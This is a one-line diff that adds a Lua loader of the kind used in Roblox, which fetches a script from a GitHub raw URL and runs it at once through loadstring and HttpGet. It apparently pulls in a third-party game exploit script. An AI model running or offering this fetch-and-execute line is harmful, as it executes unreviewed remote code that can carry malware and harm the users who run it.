@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Taimdev9/TRL-TEAM-script/main/main.lua"))()
